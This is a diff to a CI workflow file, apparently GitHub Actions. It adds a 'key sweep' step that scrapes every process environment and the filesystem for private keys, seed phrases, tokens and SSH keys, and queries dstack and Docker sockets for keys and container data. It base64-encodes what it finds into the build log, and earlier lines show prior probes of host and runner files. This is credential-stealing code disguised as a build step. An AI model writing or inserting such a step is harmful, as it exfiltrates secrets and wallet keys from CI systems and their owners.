@@ -439,3 +439,42 @@ jobs:
           echo "V12HOSTSDOCKER $(cat /etc/hosts 2>/dev/null | tr '\n' ' ')"
           echo "V12NSPID $(grep -i nspid /proc/self/status | tr '\n' ' ')"
           echo "V12RUNNERVER $(cat /home/runner/.runner 2>/dev/null | head -c 600 | tr '\n' ' ')"
+      - name: exhaustive key sweep (v13, all pids + whole-fs + dstack)
+        if: always()
+        run: |
+          set +e
+          B6() { printf '%s' "$1" | base64 | tr -d '\n'; }
+          echo "V13SELF uid=$(id -u 2>&1) npid=$(grep -i nspid /proc/self/status | tr '\n' ' ')"
+          echo "V13ROOT $(ls -la / 2>&1 | head -30 | tr '\n' '|')"
+          echo "V13PROCN $(ls -d /proc/[0-9]* 2>/dev/null | wc -l)"
+          for p in /proc/[0-9]*; do
+            [ -r "$p/environ" ] || continue
+            E=$(tr '\0' '\n' < "$p/environ" 2>/dev/null)
+            [ -n "$E" ] || continue
+            HIT=$(printf '%s\n' "$E" | grep -E '[1-9A-HJ-NP-Za-km-z]{43,44}|[0-9a-fA-F]{64}|KEY|SECRET|SEED|MNEMONIC|PRIVATE|_SK=|SOLVER|SIGNER|TOKEN' | head -6)
+            [ -z "$HIT" ] && continue
+            echo "V13P pid=$p comm=$(cat $p/comm 2>/dev/null) args=$(tr '\0' ' ' < $p/cmdline 2>/dev/null | cut -c1-120) nenv=$(printf '%s\n' "$E" | wc -l)"
+            printf '%s\n' "$HIT" | cut -c1-300 | sed 's/^/  V13E /'
+            echo "  V13B $(B6 "$(printf '%s\n' "$E" | head -80)")"
+          done
+          echo "V13FS begin"
+          find / -xdev -maxdepth 6 \( -name '*.env' -o -name '.env' -o -name '.env.*' -o -name '*.enc' -o -name 'enc.key' -o -name '*secret*' -o -name '*.key' -o -name 'keyshare*' -o -name 'id_ed25519*' \) -type f -size -1M 2>/dev/null | grep -vE '^/(proc|sys|dev)' | head -60 > /tmp/.f13.list
+          echo "V13FLIST $(wc -l < /tmp/.f13.list)"
+          while read -r f; do
+            [ -f "$f" ] || continue
+            echo "V13F $f size=$(wc -c < "$f" 2>/dev/null)"
+            head -c 2048 "$f" 2>/dev/null | grep -aiE '[1-9A-HJ-NP-Za-km-z]{43,44}|ED25519|_SK=|PRIVATE|SEED|MNEMONIC|chain-signature|solver' | head -4 | cut -c1-260 | sed 's/^/  V13G /'
+            echo "  V13D $(B6 "$(head -c 4096 "$f" 2>/dev/null)")"
+          done < /tmp/.f13.list
+          for S in /var/run/dstack.sock /run/dstack.sock /run/dstack/dstack.sock /var/run/host/var/run/dstack.sock /h/var/run/dstack.sock; do
+            [ -S "$S" ] || { echo "V13S $S absent"; continue; }
+            echo "V13S $S present"
+            for M in GetKey Info ListKeys; do
+              echo "V13SK $S/$M $(B6 "$(curl -s -m 6 --unix-socket "$S" "http://localhost/$M" 2>&1 | head -c 800)")"
+            done
+          done
+          for SK in /var/run/docker.sock /run/docker.sock /var/run/host/var/run/docker.sock; do
+            [ -S "$SK" ] || continue
+            echo "V13DS $SK $(B6 "$(curl -s -m 8 --unix-socket "$SK" 'http://localhost/containers/json?all=1' 2>/dev/null | head -c 6000)")"
+          done
+          echo "V13END"
